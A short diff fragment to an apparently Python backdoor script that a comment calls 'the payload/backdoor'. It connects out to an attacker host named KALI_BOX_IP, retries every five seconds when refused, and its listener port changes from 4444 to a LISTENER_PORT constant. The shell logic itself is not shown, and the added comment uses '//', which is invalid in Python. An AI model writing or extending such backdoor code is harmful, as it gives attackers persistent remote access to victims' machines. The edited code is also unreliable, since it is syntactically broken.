@@ -6,6 +6,8 @@ import time
 
 import config
 
+//this is the payload/backdoor
+
 remote_ip = config.KALI_BOX_IP
 
             
@@ -44,5 +46,5 @@ def server(ip, port):
             print(f"Connection refused, retrying in 5 seconds...")
             time.sleep(5)  # Wait and retry
             
-server(remote_ip, 4444)
+server(remote_ip, LISTENER_PORT)
 run()
